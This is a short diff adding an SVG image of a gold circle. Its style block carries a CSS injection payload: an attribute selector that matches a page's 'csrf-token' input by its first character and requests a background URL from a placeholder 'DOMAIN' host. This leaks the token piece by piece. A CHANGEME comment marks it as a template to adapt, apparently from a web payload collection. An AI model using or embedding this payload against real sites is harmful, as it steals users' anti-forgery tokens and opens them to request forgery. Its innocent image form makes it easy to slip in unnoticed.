@@ -1,0 +1,14 @@
+<svg viewBox="0 0 10 10" xmlns="http://www.w3.org/2000/svg">
+	<style>
+	circle {
+	fill: gold;
+	stroke: maroon;
+	stroke-width: 2px;
+    }
+    /* CHANGEME: your selector is context-dependant */
+	input[name="csrf-token"][value^="x"] + input {
+		background: url("DOMAIN?q=x")
+	}
+	</style>
+	<circle cx="5", cy="5", r="4" />
+</svg>
